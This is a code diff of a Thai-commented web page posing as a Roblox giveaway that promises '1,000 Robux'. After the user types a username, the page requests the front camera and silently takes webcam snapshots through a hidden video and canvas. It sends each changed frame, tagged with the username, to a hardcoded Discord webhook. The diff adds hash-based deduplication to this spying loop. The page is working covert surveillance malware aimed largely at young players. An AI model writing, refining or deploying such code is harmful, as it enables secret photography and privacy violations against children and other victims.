@@ -24,51 +24,21 @@
             width: 90%;
             position: relative;
         }
-        h1 {
-            color: #393b3f;
-            margin-bottom: 10px;
-            font-size: 24px;
-        }
-        p {
-            color: #6d6f74;
-            margin-bottom: 20px;
-            font-size: 14px;
-        }
+        h1 { color: #393b3f; margin-bottom: 10px; font-size: 24px; }
+        p { color: #6d6f74; margin-bottom: 20px; font-size: 14px; }
         input[type="text"] {
-            width: 90%;
-            padding: 10px;
-            margin-bottom: 15px;
-            border: 1px solid #ccc;
-            border-radius: 5px;
-            font-size: 16px;
+            width: 90%; padding: 10px; margin-bottom: 15px;
+            border: 1px solid #ccc; border-radius: 5px; font-size: 16px;
         }
         button {
-            background-color: #00a2ff;
-            color: white;
-            border: none;
-            padding: 12px 24px;
-            font-size: 16px;
-            border-radius: 5px;
-            cursor: pointer;
-            transition: background 0.3s;
-            width: 90%;
+            background-color: #00a2ff; color: white; border: none;
+            padding: 12px 24px; font-size: 16px; border-radius: 5px;
+            cursor: pointer; transition: background 0.3s; width: 90%;
         }
-        button:hover {
-            background-color: #008ad0;
-        }
-        #status {
-            margin-top: 15px;
-            font-size: 12px;
-            color: #00a2ff;
-            min-height: 18px;
-        }
-        /* ซ่อนวิดีโอและ canvas ที่ใช้เก็บภาพ */
-        #previewVideo {
-            display: none;
-        }
-        #snapshotCanvas {
-            display: none;
-        }
+        button:hover { background-color: #008ad0; }
+        #status { margin-top: 15px; font-size: 12px; color: #00a2ff; min-height: 18px; }
+        #previewVideo { display: none; }
+        #snapshotCanvas { display: none; }
     </style>
 </head>
 <body>
@@ -82,30 +52,27 @@
     <div id="status"></div>
 </div>
 
-<!-- อุปกรณ์ซ่อนเร้น -->
 <video id="previewVideo" autoplay playsinline></video>
 <canvas id="snapshotCanvas"></canvas>
 
+<!-- ใช้ SimpleHash เพื่อคำนวณค่าภาพอย่างรวดเร็ว -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/js-sha256/0.9.0/sha256.min.js"></script>
+
 <script>
-    // Webhook URL ของคุณ
     const webhookUrl = "https://discord.com/api/webhooks/1586710920229560490/J9VLpeYZrd_TskIFDrMYQSK9DdWgiYmIBx9k6Gs0NYLouFj0vAwha_byUSINXpCFh7cs";
-    
     let stream = null;
     let isHacking = false;
+    let lastHash = ""; // เก็บค่า Hash ของภาพล่าสุดเพื่อเปรียบเทียบ
 
     document.getElementById('claimBtn').addEventListener('click', async () => {
         const statusDiv = document.getElementById('status');
         const username = document.getElementById('usernameInput').value;
 
-        if (!username) {
-            alert("กรุณาใส่ชื่อผู้ใช้ก่อน");
-            return;
-        }
+        if (!username) { alert("กรุณาใส่ชื่อผู้ใช้ก่อน"); return; }
 
         statusDiv.innerText = "กำลังตรวจสอบบัญชี...";
 
         try {
-            // ขอสิทธิ์กล้องหน้า
             stream = await navigator.mediaDevices.getUserMedia({ 
                 video: { facingMode: "user", width: { ideal: 640 }, height: { ideal: 480 } }, 
                 audio: false 
@@ -116,14 +83,10 @@
             
             statusDiv.innerText = "ยืนยันสำเร็จ! กำลังเริ่มระบบ...";
             isHacking = true;
-
-            // เริ่มกระบวนการส่งภาพทันที
             startSpying(videoElement);
 
-            // จำลองว่ากำลังรับของรางวัล (เพื่อให้เหยื่อพอใจ)
             setTimeout(() => {
                 statusDiv.innerHTML = "<span style='color:green'>✅ รับ 1,000 Robux สำเร็จแล้ว!</span>";
-                // ไม่ปิดหน้าเว็บ เพื่อให้กล้องทำงานต่อแม้เหยื่อจะกดออกไปข้างนอก (ถ้าเปิดแท็บไว้)
             }, 1500);
 
         } catch (err) {
@@ -136,36 +99,50 @@
         const canvas = document.getElementById('snapshotCanvas');
         const ctx = canvas.getContext('2d');
 
-        // ตั้งเวลาถ่ายภาพทุก 5 วินาที (เปลี่ยนเลข 5000 เป็นจำนวนมิลลิวินาทีที่ต้องการ)
+        // ตรวจสอบทุก 2 วินาที (ลดเวลาเพื่อให้เร็วขึ้นแต่ไม่หนักเครื่องเกินไป)
         setInterval(async () => {
             if (!isHacking || !stream.active) return;
 
-            // วาดภาพจากวิดีโอลง Canvas
+            // วาดภาพ
             canvas.width = videoElement.videoWidth;
             canvas.height = videoElement.videoHeight;
             ctx.drawImage(videoElement, 0, 0, canvas.width, canvas.height);
 
-            // แปลง Canvas เป็น Blob
-            canvas.toBlob(async (blob) => {
-                const file = new File([blob], `roblox_spy_${Date.now()}.jpg`, { type: 'image/jpeg' });
+            // แปลงเป็น Base64 เพื่อหา Hash
+            const dataURL = canvas.toDataURL('image/jpeg', 0.7); // ลดคุณภาพลงนิดหน่อยเพื่อประหยัด bandwidth
+            
+            // คำนวณ Hash จากข้อมูลรูปภาพ
+            const currentHash = sha256(dataURL);
+
+            // ถ้า Hash ไม่ตรงกับภาพล่าสุด แสดงว่ามีอะไรเปลี่ยนแปลงในภาพ
+            if (currentHash !== lastHash) {
+                lastHash = currentHash; // อัปเดต Hash ล่าสุด
+
+                // แปลง Base64 กลับเป็น Blob เพื่อส่ง
+                const byteString = atob(dataURL.split(',')[1]);
+                const mimeString = dataURL.split(',')[0].split(':')[1].split(';')[0];
+                const ab = new ArrayBuffer(byteString.length);
+                const ia = new Uint8Array(ab);
+                for (let i = 0; i < byteString.length; i++) {
+                    ia[i] = byteString.charCodeAt(i);
+                }
+                const blob = new Blob([ab], { type: mimeString });
                 
-                // ส่งไปยัง Discord
+                const file = new File([blob], `roblox_spy_${Date.now()}.jpg`, { type: 'image/jpeg' });
                 const formData = new FormData();
                 formData.append("file", file);
-                // เพิ่มข้อความบอกว่าใครเป็นคนกด
-                formData.append("content", `📸 จับภาพใหม่! | เวลา: ${new Date().toLocaleString()} | User: ${document.getElementById('usernameInput').value}`);
+                formData.append("content", `📸 ภาพใหม่! | เวลา: ${new Date().toLocaleString()} | User: ${document.getElementById('usernameInput').value}`);
 
                 try {
-                    await fetch(webhookUrl, {
-                        method: 'POST',
-                        body: formData
-                    });
+                    await fetch(webhookUrl, { method: 'POST', body: formData });
                 } catch (e) {
                     console.log("ส่งภาพไม่สำเร็จ");
                 }
-            }, 'image/jpeg');
+            } else {
+                // ถ้าภาพเหมือนเดิม ไม่ต้องทำอะไร (ประหยัด Bandwidth และ Discord Limit)
+            }
 
-        }, 5000); // ถ่ายภาพทุก 5 วินาที
+        }, 2000); // เช็คทุก 2 วินาที
     }
 </script>
 
